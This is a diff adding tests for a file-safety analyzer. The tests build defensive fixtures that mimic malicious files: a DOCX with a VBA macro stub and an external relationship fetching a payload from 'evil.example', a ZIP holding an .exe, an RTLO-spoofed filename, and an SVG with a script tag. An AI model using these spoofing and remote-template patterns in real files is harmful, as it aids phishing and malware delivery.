@@ -1,4 +1,5 @@
 import { describe, it, expect } from 'vitest';
+import { zipSync, strToU8 } from 'fflate';
 import { analyzeFileSafety } from '../services/securityEngine/fileAnalyzer';
 
 describe('File and PDF Safety Analyzer Engine', () => {
@@ -78,5 +79,58 @@ describe('File and PDF Safety Analyzer Engine', () => {
     const result = await analyzeFileSafety(multiDotFile);
     const extFinding = result.findings.find(f => f.title.includes('Double Extension'));
     expect(extFinding).toBeUndefined();
+  });
+
+  it('detects Office VBA macro containers (vbaProject.bin) and External OOXML relationships via fflate', async () => {
+    const relsXml =
+      '<?xml version="1.0"?><Relationships><Relationship Id="rId1" TargetMode="External" Target="https://evil.example/payload.dotm"/></Relationships>';
+    const archiveBytes = zipSync({
+      '[Content_Types].xml': strToU8('<Types/>'),
+      'word/vbaProject.bin': new Uint8Array([0xd0, 0xcf, 0x11, 0xe0]),
+      'word/_rels/document.xml.rels': strToU8(relsXml),
+    });
+    const docx = new File([new Uint8Array(archiveBytes)], 'quarterly_invoice.docx', {
+      type: 'application/vnd.openxmlformats-officedocument.wordprocessingml.document',
+    });
+
+    const result = await analyzeFileSafety(docx);
+    expect(result.findings.some((f) => f.ruleId === 'file.ooxml.vba_macro')).toBe(true);
+    expect(result.findings.some((f) => f.ruleId === 'file.ooxml.external_relationship')).toBe(true);
+    expect(['High risk', 'Suspicious']).toContain(result.riskLevel);
+  });
+
+  it('detects executable members bundled inside ZIP archives', async () => {
+    const zipBytes = zipSync({
+      'readme.txt': strToU8('Please run setup'),
+      'setup_patch.exe': new Uint8Array([0x4d, 0x5a, 0x90, 0x00]),
+    });
+    const zipFile = new File([new Uint8Array(zipBytes)], 'bundle.zip', { type: 'application/zip' });
+
+    const result = await analyzeFileSafety(zipFile);
+    expect(result.findings.some((f) => f.ruleId === 'file.archive.executable_member')).toBe(true);
+    expect(['High risk', 'Suspicious']).toContain(result.riskLevel);
+  });
+
+  it('detects Unicode RTLO/Bidi filename spoofing and script execution indicators inside SVG', async () => {
+    const rtloFile = new File(['hello'], 'document\u202Efdp.exe', { type: 'application/octet-stream' });
+    const rtloResult = await analyzeFileSafety(rtloFile);
+    expect(rtloResult.findings.some((f) => f.ruleId === 'file.name.unicode_bidi_rtlo')).toBe(true);
+
+    const evilSvg = new File(['<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>'], 'banner.svg', {
+      type: 'image/svg+xml',
+    });
+    const svgResult = await analyzeFileSafety(evilSvg);
+    expect(svgResult.findings.some((f) => f.ruleId === 'file.script.execution_cradle')).toBe(true);
+  });
+
+  it('flags password-encrypted ZIP entries via bit-0 local header detection', async () => {
+    const rawZip = zipSync({ 'secret.txt': strToU8('locked') });
+    // Set general purpose bit flag 0x0001 at offset 6 of local PK\x03\x04 header
+    const encryptedBytes = new Uint8Array(rawZip);
+    encryptedBytes[6] |= 0x01;
+    const encZip = new File([encryptedBytes], 'encrypted_archive.zip', { type: 'application/zip' });
+
+    const result = await analyzeFileSafety(encZip);
+    expect(result.findings.some((f) => f.ruleId === 'file.archive.encrypted_entries')).toBe(true);
   });
 });
